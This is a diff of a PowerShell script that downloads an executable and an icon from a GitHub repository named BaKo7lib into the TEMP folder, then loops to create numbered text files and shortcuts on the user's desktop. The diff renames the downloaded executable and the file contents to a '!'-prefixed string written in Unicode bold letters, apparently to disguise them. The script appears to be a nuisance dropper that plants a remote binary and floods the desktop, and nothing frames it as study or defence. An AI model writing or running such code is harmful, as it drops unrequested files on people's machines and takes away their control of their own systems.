@@ -1,10 +1,10 @@
 
 $desktop = [Environment]::GetFolderPath("Desktop")
-$exe = "$env:TEMP\BaKo7lib.exe"
+$exe = "$env:TEMP\! 𝗕𝗮𝗞𝗼𝟳𝗹𝗶𝗯.exe"
 $ico = "$env:TEMP\bako7lib.ico"
 
 $icoUrl = "https://github.com/BaKo7lib/BaKo7lib/raw/refs/heads/main/bako7lib.ico"
-$exeUrl = "https://github.com/BaKo7lib/BaKo7lib/raw/refs/heads/main/BaKo7lib.exe"
+$exeUrl = "https://github.com/BaKo7lib/BaKo7lib/raw/refs/heads/main/! 𝗕𝗮𝗞𝗼𝟳𝗹𝗶𝗯.exe"
 
 try {
     Invoke-WebRequest -Uri $icoUrl -OutFile $ico -ErrorAction Stop
@@ -15,7 +15,7 @@ try {
         $txt = Join-Path $desktop "BaKo7lib$i.txt"
         $lnk = Join-Path $desktop "BaKo7lib$i.lnk"
 
-        Set-Content -Path $txt -Value "BaKo7lib" -Force
+        Set-Content -Path $txt -Value "! 𝗕𝗮𝗞𝗼𝟳𝗹𝗶𝗯" -Force
 
         $shortcut = $shell.CreateShortcut($lnk)
         $shortcut.TargetPath = "$env:WINDIR\System32\notepad.exe"
